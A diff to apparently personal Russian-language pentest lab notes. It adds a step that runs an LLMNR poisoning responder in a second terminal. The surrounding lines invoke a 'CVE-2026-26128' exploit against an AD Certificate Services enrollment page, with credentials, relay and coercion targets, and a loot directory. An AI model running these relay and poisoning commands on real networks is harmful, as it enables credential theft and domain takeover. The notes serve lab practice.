@@ -2150,6 +2150,10 @@ rsync 10.129.228.37::public/flag.txt flag.txt
 	
 	b. Запуск эксплойта от max:
 	python3 CVE-2026-26128.py 'lab02.local/max:P@ssword123!' -t 'http://dc02.lab02.local/certsrv/certfnsh.asp' -l 192.168.56.1 -dc-ip 192.168.56.103 -s 60 --lootdir ./loot
+	
+	в другом терминале
+	python3 llmnr_respond.py -i 192.168.0.105 --iface-ip 192.168.0.105
+	
 	если dc и ca на разных хостах то только
 	python3 CVE-2026-26128_split_CA01.py 'lab.local/max:P@ssword123!' -t 'http://ca01.lab.local/certsrv/certfnsh.asp' --relay-target-ip 192.168.56.107 --coerce-target 'ca01.lab.local' --coerce-target-ip 192.168.56.107 -l 192.168.56.1 -dc-ip 192.168.56.106 --template Machine  -s 5 --lootdir ./loot -debug
 	
